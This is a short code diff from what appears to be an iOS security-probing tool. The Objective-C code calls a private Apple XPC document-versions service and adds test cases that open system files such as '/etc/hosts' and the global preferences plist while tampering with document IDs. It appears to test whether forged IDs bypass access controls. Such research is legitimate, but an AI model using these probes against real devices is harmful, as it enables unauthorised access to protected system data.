@@ -2280,7 +2280,7 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                             dispatch_semaphore_signal(opSem);
                                         };
                                         ((void (*)(id, SEL, int64_t, NSString *, NSArray *, void (^)(NSArray *, NSData *, NSData *, NSError *)))objc_msgSend)(
-                                            pOp, getAddsSel, callSid, @"com.apple.documentversions", @[@"kp_nonexistent"], getBlk);
+                                            pOp, getAddsSel, callSid, @"com.apple.documentversions", @[qRegName], getBlk);
                                         dispatch_semaphore_wait(opSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
                                     }
                                 }
@@ -2296,13 +2296,16 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     { "fh+docid_1", 1ULL, NULL },
                                     { "fh+docid_5", 5ULL, NULL },
                                     { "fh+docid_10", 10ULL, NULL },
-                                    { "etc_hosts+ownDoc", xpcDocId, "/etc/hosts" }
+                                    { "etc_hosts+ownDoc", xpcDocId, "/etc/hosts" },
+                                    { "pref+ownDoc", xpcDocId, "/private/var/mobile/Library/Preferences/.GlobalPreferences.plist" },
+                                    { "pref+docid_5", 5ULL, "/private/var/mobile/Library/Preferences/.GlobalPreferences.plist" },
+                                    { "pref+docid_10", 10ULL, "/private/var/mobile/Library/Preferences/.GlobalPreferences.plist" }
                                 };
                                 for (size_t ci = 0; ci < sizeof(openCases) / sizeof(openCases[0]); ci++) {
                                     NSFileHandle *cFh = openCases[ci].path ? [NSFileHandle fileHandleForReadingAtPath:[NSString stringWithUTF8String:openCases[ci].path]] : fh;
                                     if (!cFh) continue;
                                     id cDocArg = [docIdObj copy];
-                                    if (openCases[ci].path == NULL && cDocArg) {
+                                    if (openCases[ci].altDoc != xpcDocId && cDocArg) {
                                         unsigned int ivCnt = 0;
                                         Ivar *ivs = class_copyIvarList(docIdClsDbg, &ivCnt);
                                         if (ivs) {
